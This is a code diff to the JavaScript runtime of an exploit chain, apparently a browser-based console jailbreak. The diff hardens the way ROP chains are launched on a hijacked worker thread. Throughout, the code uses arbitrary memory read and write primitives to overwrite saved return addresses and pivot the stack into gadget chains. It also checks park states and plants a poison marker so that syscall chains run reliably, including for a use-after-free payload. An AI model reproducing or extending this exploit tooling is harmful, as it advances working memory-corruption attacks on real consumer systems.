@@ -81,6 +81,14 @@ function log(message, type = "log") {
 }
 
 const ROP_WAIT_MS = 20000;
+// Time to wait for the worker to be parked in its libkernel wait before arming
+// a chain onto it, see waitForPark() in prepareRop().
+const ROP_PARK_MS = 10000;
+// restoreHook() writes the saved return-address fingerprint before the worker
+// has finished unwinding its message handler. Require a quiet interval with
+// that fingerprint before treating the slot as proof that the worker is ready
+// for another chain.
+const ROP_PARK_SETTLE_MS = 1;
 
 function jbmark(tag, detail) {
   try {
@@ -187,14 +195,66 @@ async function prepareRop(p) {
   const originalReturnAddress = p.read8(returnAddress);
   const stackPointerSlot = returnAddress.add32(0x8);
 
+  // Opt-in synchronisation gates (waitForPark, restoreHook, armedCall poison).
+  // Off by default -- the fire-and-forget path Poops relies on. Relapse opts in
+  // from its payload entry, because the AIO UAF sweep is syscall-heavy enough
+  // that arming the next chain while the worker is still awake produces
+  // false completions and idle-hook crashes.
+  let syncGates = false;
+
   function prepareChain(chain) {
     chain.push(gadgets["pop rdi"]);
     chain.push(originalContext);
     chain.push(libSceLibcInternalBase.add32(OFFSET_lc_setjmp));
   }
 
+  // Put the worker's real return address back into its parked slot. The hook is
+  // only valid while a chain is staged; leaving it installed while idle means a
+  // spurious wake pivots RSP into a cleared (zeroed) chain buffer and executes
+  // garbage on the worker thread (SIGSEGV / console freeze). The next launch
+  // re-arms it.
+  function restoreHook() {
+    p.write8(returnAddress, originalReturnAddress);
+  }
+
+  // The chain is consumed by the worker's kernel-side wake `ret` through the
+  // armed slot, so the worker must be parked in the libkernel wait at launch
+  // time. If it is awake inside its JS event loop, postMessage(0) is consumed
+  // directly by JS and answered immediately without the staged chain running;
+  // armedCall() then reports the chain as never executed. When the worker is
+  // parked, its saved return slot holds `originalReturnAddress` (the libkernel
+  // worker-wait fingerprint captured at boot), so checking that slot before
+  // arming gates the launch on the park state.
+  function workerParked() {
+    const slot = p.read8(returnAddress);
+    return slot.hi === originalReturnAddress.hi && slot.low === originalReturnAddress.low;
+  }
+
+  async function waitForPark(what) {
+    const deadline = Date.now() + ROP_PARK_MS;
+    let parkedSince = null;
+    while (true) {
+      if (workerParked()) {
+        if (parkedSince === null) parkedSince = Date.now();
+        if (Date.now() - parkedSince >= ROP_PARK_SETTLE_MS) return;
+      } else {
+        parkedSince = null;
+      }
+
+      if (Date.now() >= deadline)
+        throw new Error(`the worker never returned to its parked slot before the ${what} - ` +
+          `refusing to arm a chain onto a worker that is awake. (Reload.)`);
+      await new Promise((resolve) => setTimeout(resolve, 1));
+    }
+  }
+
   // Launch chain without awaiting worker completion (for blocking syscalls like accept).
-  function launchChainDetached(chain) {
+  // NOTE: this path intentionally leaves the hook installed, because the worker
+  // consumes the slot when the pending syscall (accept) completes asynchronously;
+  // net.js waits for the result and then drains the worker with a GETPID chain,
+  // which passes through the gates again.
+  async function launchChainDetached(chain) {
+    if (syncGates) await waitForPark("detached chain launch");
     const originalStackPointer = p.read8(stackPointerSlot);
     chain.push_write8(originalContext, originalReturnAddress);
     chain.push_write8(originalContext.add32(0x10), returnAddress);
@@ -211,6 +271,7 @@ async function prepareRop(p) {
   }
 
   async function launchChain(chain) {
+    if (syncGates) await waitForPark("chain launch");
     const originalStackPointer = p.read8(stackPointerSlot);
     chain.push_write8(originalContext, originalReturnAddress);
     chain.push_write8(originalContext.add32(0x10), returnAddress);
@@ -234,8 +295,14 @@ async function prepareRop(p) {
       worker.postMessage(0);
     });
 
-    if (!completed)
+    if (!completed) {
+      // Even if the chain is still in flight, restoring the slot is the
+      // correct recovery: the chain epilogue longjmps to this slot and rets
+      // back into the worker's normal park.
+      if (syncGates) restoreHook();
       throw new Error(`the rop worker never answered in ${ROP_WAIT_MS / 1000}s - refusing to continue on a chain that never ran. (Reload.)`);
+    }
+    if (syncGates) restoreHook();
   }
 
   const runtime = {
@@ -251,6 +318,8 @@ async function prepareRop(p) {
     pre_chain: prepareChain,
     launch_chain: launchChain,
     launch_chain_detached: launchChainDetached,
+    enableSyncGates: () => { syncGates = true; },
+    disableSyncGates: () => { syncGates = false; },
     malloc,
     stringify,
     writestr,
@@ -263,6 +332,21 @@ async function prepareRop(p) {
   const chain = new worker_rop(runtime);
 
   const JB_POISON = new int64(0xdeadbeef, 0x00c0ffee);
+
+  // A spurious wake can make the worker fire onmessage without ever running the
+  // staged chain; the payload would then read a stale slot as the syscall
+  // result. While the sync gates are enabled, seed the return slot before each
+  // launch and refuse the result when the chain provably never executed.
+  const baseCall = chain.call.bind(chain);
+  chain.call = async function armedCall(rip, rdi, rsi, rdx, rcx, r8, r9) {
+    if (syncGates) p.write8(chain.return_value, JB_POISON);
+    const result = await baseCall(rip, rdi, rsi, rdx, rcx, r8, r9);
+    if (syncGates && result.low == JB_POISON.low && result.hi == JB_POISON.hi) {
+      throw new Error("worker chain did not execute; the return slot still holds the poison marker");
+    }
+    return result;
+  };
+
   p.write8(chain.return_value, JB_POISON);
   const pid = await chain.syscall(SYS_GETPID);
   if (pid.low == JB_POISON.low && pid.hi == JB_POISON.hi) {
